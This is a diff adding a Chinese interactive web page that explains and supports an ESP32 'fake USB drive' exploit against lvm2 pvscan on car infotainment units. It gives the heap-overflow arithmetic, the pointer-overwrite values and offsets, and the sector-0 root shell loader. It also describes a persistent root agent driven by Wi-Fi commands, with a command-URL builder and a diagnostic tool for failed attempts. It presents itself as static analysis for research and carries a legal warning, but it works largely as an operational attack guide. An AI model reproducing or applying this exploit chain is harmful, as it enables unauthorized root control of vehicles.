+        <p>只针对 <b>lvm2 2.03.31 + B 布局 + filter 偏移 0x66030 + 32 个 udev 环境变量</b>（内核 5.4 无 <code>DISKSEQ</code>）。OTA 改了 lvm2/udev/内核（尤其 6.x 引入 DISKSEQ 变成 33 个变量）就失效；换 A 布局的 rootfs 也要换 blob 重烧——现固件已经不会自动试 44 个候选了。</p>
+      </div>
+      <div class="card">
+        <h3><span class="pill w">中</span>通道本身很脆</h3>
+        <p>单命令串行；命令 ≤480 字节（超出直接截断）；输出 ≤16 KiB；<b>没有超时</b>——一条卡住的命令会把 agent 堵死；USB 重插可能拉起<b>第二个 agent</b>，同一条命令被执行两次；命令 id 是 32 位随机数，理论上会撞。</p>
+      </div>
+      <div class="card">
+        <h3><span class="pill w">中</span>证据有限</h3>
+        <p>包内"真车成功"只有<b>一次、自述、截断</b>的 marker 证据（旧固件语义）；当前 agent 版固件在真车上端到端跑通<b>没有随包证据</b>。包里也没提供失败样本和成功率。</p>
+      </div>
+      <div class="card">
+        <h3><span class="pill m">低</span>可能的副作用</h3>
+        <p>被劫持的是带 archive/backup 逻辑的 root lvm 进程，不能排除在车机上留下 <code>/etc/lvm</code>、<code>/run/lvm</code>、<code>/tmp/lvm-pwned</code> 等痕迹；板子从车机 USB 取电，Wi-Fi 峰值电流可能掉电重启。</p>
+      </div>
+    </div>
+
+    <h2>合规提醒</h2>
+    <div class="card">
+      <p class="ink" style="margin-top:0">对非自有车辆使用涉嫌违法；即使车辆为本人所有，也可能违反车辆软件许可、保修条款以及车辆网络安全相关法规。请仅在自己拥有、且不在公共道路行驶的车辆上，或隔离台架 / 实验环境中研究；行车途中不要操作。</p>
+    </div>
+
+    <h2>本页信息从哪来</h2>
+    <div class="card">
+      <p class="ink" style="margin-top:0">全部来自对 <code>esp32-lvm-gadget</code> 文件包的<b>静态分析</b>（只读、未执行）：报告全文见仓库根目录 <a href="https://github.com/Kaiser-DMr/esp32-lvm-gadget-static-analysis" target="_blank" rel="noopener">README.md</a>；原始 12 个文件见 <code>esp32-lvm-gadget/</code> 目录。</p>
+      <p>本文档与报告采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank" rel="noopener">CC BY-NC-SA 4.0</a> 许可；完整免责声明见仓库首页。</p>
+    </div>
+  </section>
+
+</main>
+
+<footer>
+  <div class="wrap">
+    <span>2026.26.300.12 root 实现 · esp32-lvm-gadget 静态分析交互图解</span>
+    <span>仅供安全研究与自有车辆学习 · CC BY-NC-SA 4.0</span>
+  </div>
+</footer>
+
+<script>
+(function(){
+  "use strict";
+  /* ---------- tabs ---------- */
+  var tabs = Array.prototype.slice.call(document.querySelectorAll('nav.tabs button'));
+  var panels = {how:document.getElementById('p-how'),files:document.getElementById('p-files'),ops:document.getElementById('p-ops'),diag:document.getElementById('p-diag'),risk:document.getElementById('p-risk')};
+  function showTab(name, push){
+    if(!panels[name]) name='how';
+    tabs.forEach(function(b){ b.setAttribute('aria-selected', b.dataset.tab===name ? 'true':'false'); });
+    Object.keys(panels).forEach(function(k){ panels[k].classList.toggle('active', k===name); });
+    if(push){ try{ history.replaceState(null,'','#'+name); }catch(e){} }
+    window.scrollTo({top:0, behavior:'instant' in window ? 'instant' : 'auto'});
+  }
+  tabs.forEach(function(b){ b.addEventListener('click', function(){ showTab(b.dataset.tab, true); }); });
+  var initial = (location.hash||'').replace('#','');
+  showTab(panels[initial] ? initial : 'how', false);
+
+  /* ---------- stepper ---------- */
+  var STEPS = [
+    { t:'插上一个"假 U 盘"', s:'ESP32 枚举成 128MiB 大容量存储',
+      tag:'硬件层', body:
+      '<p>板子（ESP32-S3）通过原生 USB 口伪装成一个 <b>128 MiB 的可写 U 盘</b>（Vendor <code>ESP32</code>，Product <code>LVM2-PV-Debug</code>）。这个"盘"是固件用 RAM 现拼出来的：</p>'+
+      '<div class="kv"><b>LBA 0</b><span>stage-1 脚本（shell，后面会被车机执行）</span><b>LBA 1</b><span><code>LABELONE</code>：告诉 LVM"我是物理卷"，UUID <code>a0sEOO-…</code></span><b>LBA 8</b><span>MDA 头：指向元数据文本在哪里</span><b>LBA 11–20</b><span>真正的恶意 VG 元数据（5088 字节）</span><b>其余</b><span>读出来全是 0</span></div>'+
+      '<p>所以固件只需内嵌 21 个扇区（10,752 字节），16MB Flash 随便放；真实 128MiB 镜像里非零的也只有这 15 个扇区。</p>'+
+      '<div class="tip">关键点：LBA 0 不在 LVM 的校验范围内（LABELONE 在 1、元数据在 8 之后），所以扇区 0 可以随便换成"要执行的脚本"而不会破坏 PV 的合法性。</div>' },
+    { t:'车机 udev 以 root 跑 pvscan', s:'69-dm-lvm.rules 第 87 行',
+      tag:'触发点', body:
+      '<p>U 盘插上后，车机内核把它认成 <code>/dev/sda</code>。udev 有一条规则 <code>69-dm-lvm.rules</code>，对每个新增块设备调用（root 身份）：</p>'+
+      '<pre>lvm pvscan --cache --listvg --checkcomplete --vgonline \\\n    --autoactivation event --udevoutput --journal=output /dev/sda</pre>'+
+      '<p>这条命令的意图是"看看这块盘是不是 LVM，是的话做自动激活"。<b>它只读块设备、不需要挂载、不需要文件系统</b>——所以一个 128MiB 全零盘加 21 个非零扇区就足够走到解析器。</p>'+
+      '<div class="tip">整个利用能成立的前提之一：车机确实有这条规则且会执行。包内证据显示真车（300.12）上确实执行了。</div>' },
+    { t:'pvscan 解析恶意元数据', s:'17 个 PV + 一个 "3.58 亿条带" 的 LV',
+      tag:'解析器', body:
+      '<p><code>pvscan</code> 读 LBA 1 认出 PV，再按 LBA 8 的指针找到 <code>seqno=2</code> 的 VG 文本 <code>testvg</code>，开始解析：</p>'+
+      '<ul><li><b>17 个 PV</b>（pv0..pv16）：<code>device_id</code> 长度故意做成 16 / 32 / 空串三种，<code>pe_count</code> 取 65536、268435456、4294967295 这类极端值——<b>这是给堆做"整形"</b>（让相邻堆块长成想要的样子）。</li>'+
+      '<li><b>1 个 LV</b>（testlv）：声明 <code>stripe_count = 357913942</code>，但后面的 <code>stripes = [...]</code> 只列了 <b>62 项</b>。</li></ul>'+
+      '<pre>type = "striped"\nstripe_count = 357913942        <b># 0x15555556，3.58 亿</b>\nstripe_size = 8192\nstripes = [ "pv5", 1, ... ]      <b># 实际只有 62 项</b></pre>'+
+      '<p>正常 LVM2 应该直接报错"数量对不上"；但它没有。</p>'+
+      '<div class="tip">注意：这份元数据并不是一个自洽的 VG（VG 里 pv0 的 id 和盘上 PV 的 UUID 都对不上，设备名还写着 QEMU 里的 <code>/dev/vdb</code>）。它只为"被解析"而生。</div>' },
+    { t:'堆越界写，指针被改', s:'62 项写进一个只够几项的空间',
+      tag:'漏洞', body:
+      '<p>解析器按声明的 <code>stripe_count</code> 算要分配多大空间，但按 <code>stripes</code> 列表的 62 项逐个写入。<code>0x15555556</code> 这个数很讲究：</p>'+
+      '<pre>0x15555556 × 12 = 0x1_0000_0008   <b># 32 位乘法正好回绕成 8 字节</b></pre>'+
+      '<p>于是只分了极小一块，却连着写入 62 个 <code>{指针, 起始 extent}</code>，把后面的堆内存踩穿——踩到的正是 lvm2 的 <code>cmd_context</code> 附近：</p>'+
+      '<div class="kv"><b>cmd+0x7d88</b><span><code>archive_params</code>（B 布局；A 布局是 0x7d90）</span><b>cmd+0x7da8</b><span><code>backup_params</code>（A 布局 0x7db0）</span><b>cmd+0x66030</b><span><code>filter</code> 指针（22 个候选就是扫这个偏移）</span></div>'+
+      '<p>62 项里有 4 个位置的数值是调好的"载荷"：<code>pe49=0x65e07</code>、<code>pe55=0xffee4f4</code>、<code>pe59=0xffb6204</code>、<code>pe61=0xfe36c71</code>。它们不是盘上真正的 extent 号，而是用来覆盖指针的。<b>pe49 = filter 偏移 F − 0x230</b>，F 一变它就线性地变；A/B 布局之间另外三个值差 +8/+16/+16。</p>'+
+      '<div class="tip">为什么还跟"udev 环境变量个数"有关：环境变量字符串就在 pvscan 启动时的堆上，多一个少一个（内核 5.4 没有 DISKSEQ 是 32 个，有就是 33 个）都会让堆位置差一截。所以这是典型的"布局敏感"利用。</div>' },
+    { t:'劫持控制流 → 执行扇区 0 脚本', s:'root 进程跑起了 LBA 0 里的 shell',
+      tag:'提权', body:
+      '<p>指针被改写后，<code>pvscan</code> 走到 lvm2 内部执行外部命令的路径（README 里叫 <code>exec_cmd</code>），被引到 PV 的<b>扇区 0</b> 当作脚本执行——而 <code>pvscan</code> 是 udev 用 root 拉起来的，所以脚本就是 <b>uid=0</b>。</p>'+
+      '<p>脚本第一行 <code>D="$0"</code>（拿设备路径，如 <code>/dev/sda</code>，不是块设备就回退 <code>/dev/sda</code>），说明它预期自己是"以设备路径为第 0 个参数"被调用的。扇区 0 有两个版本：</p>'+
+      '<pre><b># marker 版（验证用）</b>\nS="MARKER-7f3a9\\n$(id)\\n$(uname -a)"\necho "$S" | dd of="$D" bs=512 seek=131072   <b># 把证据写回 U 盘</b>\n\n<b># agent loader 版（当前固件）</b>\ndd if="$D" bs=512 skip=131072 count=16 | setsid /bin/sh &amp;   <b># 从 U 盘取 agent 脚本常驻</b>\nexit 0</pre>'+
+      '<div class="tip">签名/收尾：<code>exit 0</code> 让 lvm2 看到的子进程退出码是 0，不容易报错；<code>setsid</code> 让 agent 脱离 udev 的会话，pvscan 退出后仍活着。</div>' },
+    { t:'root agent 与 Wi-Fi 命令通道', s:'用 U 盘的几个扇区当"信箱"',
+      tag:'交互', body:
+      '<p>agent 脚本（1777 字节，存在 ESP32 内存里，不在车机上）被 <code>sh</code> 从管道读入后进入死循环：</p>'+
+      '<ul><li>每秒 <code>blockdev --flushbufs</code> + <code>O_DIRECT</code> 读 <b>LBA 131200</b>（命令信箱），绕过页缓存保证读到最新命令；</li>'+
+      '<li>看到新的 <code>id</code> 就 <code>/bin/sh -c "$cmd"</code>，输出写到 <b>LBA 131264</b>（最多 32 扇区=16KiB），状态 <code>id rc</code> 写到 <b>LBA 131328</b>；</li>'+
+      '<li>ESP32 在 <code>msc_write</code> 里把这些写入截获进 RAM，网页/接口 <code>/out</code> 就能读出来。</li></ul>'+
+      '<p>完整回路：<b>手机连热点 → 打开 192.168.4.1/ui 或 GET /cmd → ESP32 RAM → LBA 131200 → 车机 root agent 执行 → 写 LBA 131264/131328 → ESP32 RAM → /out 显示</b>。</p>'+
+      '<div class="tip">为什么不直接用 <code>cat</code> 读？因为车机内核会缓存块设备页，不绕过缓存就会一直读到旧命令——所以用了 <code>iflag=direct</code> + <code>blockdev --flushbufs</code>。</div>' }
+  ];
+  var stepsBox = document.getElementById('steps'), detailBox = document.getElementById('stepDetail'), cur = 0;
+  STEPS.forEach(function(s,i){
+    var b=document.createElement('button');
+    b.innerHTML='<span class="n">'+(i+1)+'</span><span><b>'+s.t+'</b><small>'+s.s+'</small></span>';
+    b.setAttribute('aria-current', i===0?'true':'false');
+    b.addEventListener('click', function(){ cur=i; render(); });
+    stepsBox.appendChild(b);
+  });
+  function render(){
+    Array.prototype.forEach.call(stepsBox.children, function(b,i){ b.setAttribute('aria-current', i===cur?'true':'false'); });
+    var s=STEPS[cur];
+    detailBox.innerHTML='<h3>'+s.t+'<span class="tag">'+s.tag+'</span></h3>'+s.body+
+      '<div class="arrows"><button id="prevStep">← 上一步</button><button id="nextStep">下一步 →</button></div>';
+    var pv=document.getElementById('prevStep'), nx=document.getElementById('nextStep');
+    pv.disabled = cur===0; nx.disabled = cur===STEPS.length-1;
+    pv.onclick=function(){ if(cur>0){cur--;render();} };
+    nx.onclick=function(){ if(cur<STEPS.length-1){cur++;render();} };
+  }
+  render();
+
+  /* ---------- files table ---------- */
+  var FILES=[
+    ['esp32-lvm-gadget.ino','14,975','da2432a4408bb4a7','固件主体：USB 大容量存储 + Wi-Fi 热点 + HTTP + 内嵌 agent 脚本','b'],
+    ['usb_blob_cmd.h','66,132','7b10c7b02243f8cc','当前 .ino 真正 include 的 blob：B_66030 元数据 + agent loader 扇区 0','b'],
+    ['usb_blob.h','66,342','7c0b83857dddc0ab','旧 blob（carfix 元数据 + marker 扇区 0），代码未引用','z'],
+    ['usb_blob_ref6.h','66,149','a54654ee6a8ecdc6','参考 blob（ref6 元数据 + marker 扇区 0），代码未引用','z'],
+    ['usb_candidates.h','2,958,275','b7f5c1b9bebbebb8','44 个候选 blob 的大表（2 种布局 × 22 filter 偏移），代码未引用','z'],
+    ['B_66030_v3_blob.bin','10,752','9712955f44fdc365','证据里的"胜出候选" blob（marker 版），= usb_candidates[0]','m'],
+    ['B_66030_v3.img.gz','132,157','b33e271ff2a59a8d','128MiB 全镜像（胜出配置），非零扇区仅 15 个','m'],
+    ['B_66030_agent.img.gz','132,166','8c07532541cda857','128MiB 全镜像（agent 版），头部 = usb_blob_cmd.h','m'],
+    ['e300_carfix_v3.img.gz','132,161','abe690251ed6c5e7','128MiB 全镜像（carfix 版），头部 = usb_blob.h','z'],
+    ['candidates.txt','4,126','1571c116e343eb53','44 个候选的名字 / F 偏移 / blob 哈希清单','z'],
+    ['CAR_ROOT_EVIDENCE.md','1,695','f14330447b070a99','自述的真车成功证据（JSON 片段 + 512 字节 marker）','w'],
+    ['README.md','4,778','04b39d4824add38a','原始使用说明（多处与当前代码不一致，见「动手操作」提示）','w']
+  ];
+  var fr=document.getElementById('fileRows');
+  FILES.forEach(function(f){
+    var tr=document.createElement('tr');
+    tr.innerHTML='<td class="mono">'+f[0]+'</td><td>'+f[1]+' B</td><td class="mono">'+f[2]+'…</td><td>'+f[3]+' <span class="pill '+f[4]+'">'+(f[4]==='b'?'在用':f[4]==='w'?'注意':'参考')+'</span></td>';
+    fr.appendChild(tr);
+  });
+
+  /* ---------- disk map ---------- */
+  var DISK = {
+    s0:{title:'LBA 0 · stage-1 脚本',cls:'hot',pill:'扇区 0',meta:[['偏移','0（512 字节）'],['内容','以 #!/bin/sh 开头的 shell 脚本'],['谁写的','压缩包内 blob 自带（可替换）'],['谁执行','被劫持后的 lvm2（root）']],
+        desc:'整条链的"最后一公里"。marker 版把 id/uname 写回 LBA 131072；agent 版从 LBA 131072 取 agent 脚本并用 setsid 拉起。两种版本只差这 438 字节。',
+        code:'#!/bin/sh\nD="$0"\n[ -b "$D" ] || D=/dev/sda\nexport D\nprintf L | dd of="$D" bs=512 seek=131329 ...\ndd if="$D" bs=512 skip=131072 count=16 | setsid /bin/sh &\nexit 0'},
+    s1:{title:'LBA 1 · LABELONE（LVM2 PV 标签）',cls:'warm',pill:'LVM 识别',meta:[['偏移','512'],['id','LABELONE · sector_xl=1 · crc=0xb654dc45 · offset_xl=0x20'],['类型','LVM2 001'],['PV UUID','a0sEOO-TyUg-7yKW-y5kI-vf12-33AH-Kcl0Hc'],['设备大小','134217728（128MiB）']],
+        desc:'blkid / lvm 只看这 512 字节就认定"这是一块 LVM 物理卷"。没有它，车机的 pvscan 不会往下读。',
+        code:'4c4142454c4f4e45 01000000 00000000 45dc54b6 20000000\n4c564d3220303031 61307345 4f4f5479 ...'},
+    s2:{title:'LBA 2–7 · 全零',cls:'zero',pill:'占位',meta:[['偏移','1024 – 4095'],['内容','全零']],desc:'对齐/占位用，LVM 不读这里。',code:'（无内容）'},
+    s8:{title:'LBA 8 · mda_header（元数据头）',cls:'warm',pill:'指针',meta:[['偏移','4096'],['checksum','0x04ee300c'],['magic','" LVM2 x[5A%r0N*>"'],['start / size','4096 / 1044480'],['raw_locns[0]','offset 0x600 → 5632，size 5088，crc 0xce1cfdde']],
+        desc:'它告诉 lvm 真正的 VG 文本在哪：4096 + 0x600 = 5632，也就是 LBA 11 开始、长 5088 字节的那段。LBA 9–10 里那 751 字节旧文本是 vgcreate 的残留，指针并不指向它。',
+        code:'0c30ee04  " LVM2 x[5A%r0N*>"  01000000  00100000 ...\nraw_locn[0]: off=0x600 size=0x13e0 crc=0xce1cfdde'},
+    s9:{title:'LBA 9–10 · 旧元数据（seqno 1 残留）',cls:'mid',pill:'残留',meta:[['偏移','4608 – 5631'],['长度','751 字节（后有零填充）'],['内容','vgcreate 生成的合法 VG（1 个 PV pv0，pe_count=31）'],['被引用？','否（raw_locn 指向别处）']],
+        desc:'制作镜像时先 vgcreate 留下的旧版本，seqno=1。它证明元数据是"先生成合法镜像、再手工改恶意"的，对运行没影响。',
+        code:'testvg {\n  seqno = 1\n  ...\n  pv0 { id = "a0sEOO-…"  device = "/dev/vdb"  pe_count = 31 }\n}'},
+    s11:{title:'LBA 11–20 · 活动元数据（seqno 2，恶意 VG）',cls:'hot',pill:'核心载荷',meta:[['偏移','5632 – 10719'],['长度','5088 字节'],['PV 数量','17 个（pv0..pv16）'],['LV','testlv：stripe_count=357913942，stripes 62 项'],['pe 关键值','pe49 0x65e07 · pe55 0xffee4f4 · pe59 0xffb6204 · pe61 0xfe36c71']],
+        desc:'真正的漏洞载荷：17 个 PV 做堆整形，testlv 用超大的 stripe_count 骗过分配计算，再用 62 项 stripes 把相邻堆（cmd_context 的 archive_params/backup_params/filter 指针）踩掉。',
+        code:'testvg {\n  seqno = 2\n  extent_size = 8192\n  physical_volumes { pv0 { … device_id = "a0a0…" pe_count = 65536 } … pv16 { device_id = "b0b0…"×32 pe_count = 268435456 } }\n  logical_volumes { testlv { segment1 { type = "striped" stripe_count = 357913942\n    stripes = [ "pv5",1, ..., "pv4",417287, ..., "pv2",266562673 ] } } }\n}'},
+    s21:{title:'LBA 21 – 131071 · 全零（合成）',cls:'zero',pill:'合成',meta:[['范围','10752 – 131071'],['内容','读出来全是 0']],
+        desc:'固件对没内容的扇区一律返回 0，不需要真的存 128MiB。注意：如果有东西读到 LBA ≥ 21，遥测里的 read_other 会变 true。',code:'（全零）'},
+    agent:{title:'LBA 131072–131075 · agent 脚本（1777 字节）',cls:'hot',pill:'root 后门',meta:[['来源','固件常量 AGENT_SCRIPT（不在车机上、不在盘上）'],['服务方式','msc_read 命中 131072 起 1777 字节就返回该常量'],['读取方','stage-1 loader：dd skip=131072 count=16 管道给 /bin/sh'],['内容长度','1777 字节，占 4 个扇区']],
+        desc:'agent 脚本本身：选可写目录（/run/lvm、/run、/dev/shm、/tmp、/root、/var/run）放 pid 和临时输出，然后进入每秒轮询循环。注意 16 个扇区里脚本后面是 0，但循环是死循环，脚本读取不会走到那些 0。',
+        code:'D="${D:-/dev/sda}"\nprintf X | dd of="$D" ... seek=131400        # 我启动了\n... 找可写目录 T ...\nprintf A | dd of="$D" ... seek=131408        # 我准备好了\nwhile true; do\n  blockdev --flushbufs "$D"\n  sec=$(dd if="$D" bs=512 skip=131200 count=1 iflag=direct)\n  printf 1 | dd of="$D" ... seek=131416      # 心跳\ndone'},
+    cmd:{title:'LBA 131200 · 命令信箱（1 扇区）',cls:'warm',pill:'下行',meta:[['格式','一行十进制随机 id + "\\n" + 命令，不足 512 字节用空格补满'],['谁写','ESP32 收到 GET/POST /cmd 后写进 RAM 的 g_cmd_sector'],['谁读','车机 root agent 每秒 O_DIRECT 读一次'],['上限','命令 480 字节']],
+        desc:'网页 /cmd 把"id + 命令"写进这个扇区。agent 靠 id 是否变化判断有没有新命令；命令里如果带换行，会被当成多行 shell 执行。',
+        code:'3141592653\nid; uname -a                                             ...（空格补满 512 字节）'},
+    out:{title:'LBA 131264–131295 · 命令输出（16 KiB）',cls:'warm',pill:'上行',meta:[['大小','32 扇区 = 16384 字节'],['谁写','agent 执行完命令后 dd 写回'],['谁截获','ESP32 msc_write 拷进 g_out'],['怎么取','GET /out，去掉尾部 NUL']],
+        desc:'命令的 stdout+stderr。超出 16KiB 的部分直接丢掉；内容里的 NUL 字节会让后面的输出在 /out 里被截断（按 C 字符串返回）。',
+        code:'（例）uid=0(root) gid=0(root) groups=0(root)\nLinux infoz 5.4.302-INFOZ #1 SMP ...'},
+    stat:{title:'LBA 131328 · 命令状态（1 扇区）',cls:'warm',pill:'完成标记',meta:[['格式','"<id> <rc>\\n"'],['谁写','agent 写完输出后写'],['判定','/out 里 sscanf 出的 id 等于当前 cmd_id 才显示 STATUS=done'],['注意','loader 写的 131329 在捕获范围之外，只能在 /events 看到']],
+        desc:'没有它，网页就不知道命令跑完没有。rc 是 /bin/sh -c 的退出码（负数也可能出现）。',
+        code:'3141592653 0'},
+    flags:{title:'LBA 131400 / 131408 / 131416 / 131424 / 131432 / 131440 / 131448 · 进度标志',cls:'mid',pill:'只能看事件',meta:[['内容','单字节：X 启动 · A 就绪 · 1 心跳 · 2 开始执行 · 3 执行完 · 4 输出写完 · 5 状态写完'],['谁写','agent 脚本'],['ESP32 怎么处理','不捕获内容，只在 /events 记一条 W lba=… len=1']],
+        desc:'调试用的"进度条"。因为新固件没有 /marker 这类回读接口，这些标志写了什么内容看不到，只能从事件日志判断"agent 走到第几步了"。',
+        code:'（每个标志 1 个字节，例如心跳扇区 131416 每秒被写一次 "1"）'}
+  };
+  var trackA=[['s0','LBA 0','脚本',3,'hot'],['s1','LBA 1','LABELONE',3,'warm'],['s2','LBA 2–7','全零',4,'zero'],['s8','LBA 8','mda_header',3,'warm'],['s9','LBA 9–10','旧元数据',4,'mid'],['s11','LBA 11–20','活动元数据',7,'hot'],['s21','LBA 21–131071','全零（合成）',11,'zero']];
+  var trackB=[['agent','131072–075','agent 脚本',5,'hot'],['gap1','…','零',3,'zero'],['cmd','131200','命令信箱',4,'warm'],['gap2','…','零',3,'zero'],['out','131264–295','输出 16KiB',6,'warm'],['gap3','…','零',2,'zero'],['stat','131328','状态',3,'warm'],['flags','131400+','进度标志',4,'mid']];
+  var dA=document.getElementById('trackA'), dB=document.getElementById('trackB'), dD=document.getElementById('diskDetail');
+  var curSeg='s0';
+  function segClick(id){ curSeg=id; renderDisk(); }
+  trackA.concat(trackB).forEach(function(s){
+    var el=document.createElement('div');
+    el.className='seg '+s[4]; el.style.flexGrow=s[3];
+    el.innerHTML='<b>'+s[1]+'</b><span>'+s[2]+'</span>';
+    el.title=s[1]+' · '+s[2];
+    el.addEventListener('click', function(){ segClick(s[0]); });
+    (trackA.indexOf(s)>=0 ? dA : dB).appendChild(el);
+    s.el=el;
+  });
+  function renderDisk(){
+    trackA.concat(trackB).forEach(function(s){ s.el.setAttribute('aria-current', s[0]===curSeg?'true':'false'); });
+    var d=DISK[curSeg];
+    var kv=d.meta.map(function(m){ return '<b>'+m[0]+'</b><span>'+m[1]+'</span>'; }).join('');
+    dD.innerHTML='<div class="title"><h3>'+d.title+'</h3><span class="pill '+d.cls+'">'+d.pill+'</span></div>'+
+      '<div class="kv">'+kv+'</div><p style="color:var(--ink);font-size:14px;margin:8px 0 0">'+d.desc+'</p>'+
+      '<pre style="margin-top:10px"><b>预览</b>\n'+d.code+'</pre>';
+  }
+  renderDisk();
+
+  /* ---------- blob table ---------- */
+  var BLOBS=[
+    ['B_66030_v3_blob.bin','9712955f','marker','417287 / 268362996 / 268132868 / 266562673','基准（= 证据里胜出候选）','m','证据'],
+    ['usb_blob_cmd.h','2c04da17','agent loader','417287 / 268362996 / 268132868 / 266562673','扇区 0 不同（438B），LBA 1..20 与基准逐字节相同','b','在用'],
+    ['usb_blob.h（carfix）','602fabf4','marker','417287 / 268363004 / 268132884 / 266562689','仅 16 字节不同：MDA 校验和 + pe55/59/61 各 +8/+16/+16','z','未引用'],
+    ['usb_blob_ref6.h','0e9b7d9f','marker','416871 / 268362996 / 268132868 / 266586921','17 字节不同：校验和 + pe49/61 重新调过','z','未引用']
+  ];
+  var br=document.getElementById('blobRows');
+  BLOBS.forEach(function(b){
+    var tr=document.createElement('tr'); if(b[6]==='在用') tr.className='hl';
+    tr.innerHTML='<td class="mono">'+b[0]+'</td><td class="mono">'+b[1]+'…</td><td>'+b[2]+'</td><td class="mono">'+b[3]+'</td><td>'+b[4]+' <span class="pill '+b[5]+'">'+b[6]+'</span></td>';
+    br.appendChild(tr);
+  });
+
+  /* ---------- copy buttons ---------- */
+  document.addEventListener('click', function(e){
+    var b=e.target.closest ? e.target.closest('.copy') : null;
+    if(!b) return;
+    var pre=b.parentNode.querySelector('pre');
+    var txt=pre ? pre.innerText : '';
+    function ok(){ b.textContent='已复制'; b.classList.add('done'); setTimeout(function(){ b.textContent='复制'; b.classList.remove('done'); }, 1400); }
+    if(navigator.clipboard && navigator.clipboard.writeText){ navigator.clipboard.writeText(txt).then(ok, fallback); } else fallback();
+    function fallback(){
+      var ta=document.createElement('textarea'); ta.value=txt; ta.style.position='fixed'; ta.style.opacity='0';
+      document.body.appendChild(ta); ta.select();
+      try{ document.execCommand('copy'); ok(); }catch(e){ b.textContent='请手动复制'; setTimeout(function(){b.textContent='复制';},1400); }
+      document.body.removeChild(ta);
+    }
+  });
+
+  /* ---------- gate ---------- */
+  var gate=document.getElementById('gate'), lock=document.getElementById('opsLock');
+  function syncGate(){ lock.classList.toggle('lock', !gate.checked); }
+  gate.addEventListener('change', syncGate); syncGate();
+
+  /* ---------- checklist ---------- */
+  Array.prototype.forEach.call(document.querySelectorAll('#checklist input'), function(cb){
+    cb.addEventListener('change', function(){ cb.closest('li').classList.toggle('done', cb.checked); });
+  });
+
+  /* ---------- command builder ---------- */
+  var cmdIn=document.getElementById('cmdIn'), cmdOut=document.getElementById('cmdOut'), cmdHint=document.getElementById('cmdHint');
+  function buildCmd(){
+    var v=cmdIn.value;
+    var bytes=new TextEncoder().encode(v).length;
+    if(!v){ cmdOut.innerHTML='<span class="dim">（输入命令后点「生成」）</span>'; cmdHint.textContent=''; return; }
+    var truncated = bytes>480 ? v.slice(0,480) : v;
+    var url='http://192.168.4.1/cmd?x='+encodeURIComponent(truncated);
+    cmdOut.textContent=url;
+    if(bytes>480){ cmdHint.innerHTML='<span style="color:var(--bad)">命令 '+bytes+' 字节，超过 480 字节上限，已截断（固件端也会截断）。</span>'; }
+    else{ cmdHint.textContent='命令长度 '+bytes+' / 480 字节'+(bytes>360?'（偏长，留意）':'')+'；生成后点「复制 URL」到浏览器或 curl 里用即可。'; }
+  }
+  document.getElementById('cmdBuild').addEventListener('click', buildCmd);
+  cmdIn.addEventListener('input', buildCmd);
+  document.getElementById('cmdCopy').addEventListener('click', function(){
+    if(!cmdOut.textContent) buildCmd();
+    var b=this, t=cmdOut.textContent;
+    function ok(){ b.textContent='已复制 URL'; setTimeout(function(){b.textContent='复制 URL';},1400); }
+    if(navigator.clipboard && navigator.clipboard.writeText){ navigator.clipboard.writeText(t).then(ok,function(){ cmdOut.focus(); }); }
+  });
+  buildCmd();
+
+  /* ---------- telemetry diagnosis ---------- */
+  var diagIn=document.getElementById('diagIn'), diagOut=document.getElementById('diagOut'), diagErr=document.getElementById('diagErr');
+  var SAMPLE={img:'B_66030',reads:90,writes:1,read_sector0:true,read_label:true,read_mda:true,read_other:true,startstop:false,first_read_lba:0,cmd_id:0,out_len:0};
+  var SAMPLE_FAIL={img:'B_66030',reads:12,writes:0,read_sector0:true,read_label:true,read_mda:false,read_other:false,startstop:false,first_read_lba:0,cmd_id:0,out_len:0};
+  document.getElementById('diagSample').addEventListener('click', function(){ diagIn.value=JSON.stringify(SAMPLE); });
+  document.getElementById('diagFail').addEventListener('click', function(){ diagIn.value=JSON.stringify(SAMPLE_FAIL); });
+  function line(k,s,txt){ return '<div class="vd '+k+'"><span class="s">'+s+'</span><span>'+txt+'</span></div>'; }
+  function diagnose(t){
+    var out=[];
+    var reads=+t.reads||0, writes=+t.writes||0;
+    if(reads===0){
+      out.push(line('bad','失败','车机一次都没读这块盘（reads=0）。说明它根本没枚举成 U 盘，或者没触发对它的扫描。'));
+      out.push(line('warn','排查','换 USB 口 / 确认该口支持数据；确认车机处于工作状态；看 /events 是否完全为空；看板子是否在枚举（USB 是否被别的设备占用）。'));
+      return out;
+    }
+    out.push(line('ok','已枚举','车机读了 '+reads+' 次、写了 '+writes+' 次扇区（first_read_lba='+(t.first_read_lba===undefined?'?':t.first_read_lba)+'）。U 盘枚举正常。'));
+    if(t.read_sector0===false || t.read_label===false){
+      out.push(line('bad','卡在枚举后','read_sector0='+t.read_sector0+'，read_label='+t.read_label+'。车机只认到有块设备，没按块设备去扫描——udev 未触发 / 端口策略 / 车机没过完启动。'));
+      return out;
+    }
+    out.push(line('ok','认出 LVM 卷','读到了 LBA 0 与 LBA 1（LABELONE）。系统已经知道这块盘"是 LVM 物理卷"。'));
+    if(t.read_mda!==true){
+      out.push(line('bad','卡在 pvscan','read_mda=false：blkid 认了，但 69-dm-lvm.rules 的 root pvscan 没有真正去解析元数据（规则缺失/被屏蔽/udev 没跑到那一步）。'));
+      return out;
+    }
+    out.push(line('ok','pvscan 在解析','read_mda=true：lvm 读了 LBA 8..20 的元数据，漏洞代码路径已走到。'));
+    if(t.read_other!==true && writes===0 && !(+t.out_len>0)){
+      out.push(line('bad','exploit 未命中','pvscan 读完了元数据，但没有任何后续动作（没读到高地址、没写入）。常见原因：lvm2 版本/布局不匹配（不是 B 布局 0x66030 或 env≠32）、或该版本已修复 → pvscan 多半直接崩了。'));
+      out.push(line('warn','怎么办','看 /events 里 read 停在哪个 LBA；确认目标车是 300.12 且 lvm2 为 2.03.31；若为 A 布局需换对应 blob 重烧。'));
+      return out;
+    }
+    if(t.read_other===true){
+      out.push(line('ok','脚本被读出','read_other=true：有东西读到了 LBA ≥ 21（agent 版就是读 131072 的 agent 脚本，说明扇区 0 的 loader 已被 root 执行）。'));
+    }
+    if(writes>0 && !(+t.cmd_id>0)){
+      out.push(line('warn','已就绪','有写入但还没发过命令（cmd_id=0）：agent 很可能已经驻留，接下来用 /cmd 发命令即可。'));
+    }
+    if(+t.cmd_id>0){
+      if(+t.out_len>0){ out.push(line('ok','命令通道通','cmd_id='+t.cmd_id+'，out_len='+t.out_len+'：命令已下发并且 agent 写回了输出，去 /out 看结果（STATUS=done 就是成功）。')); }
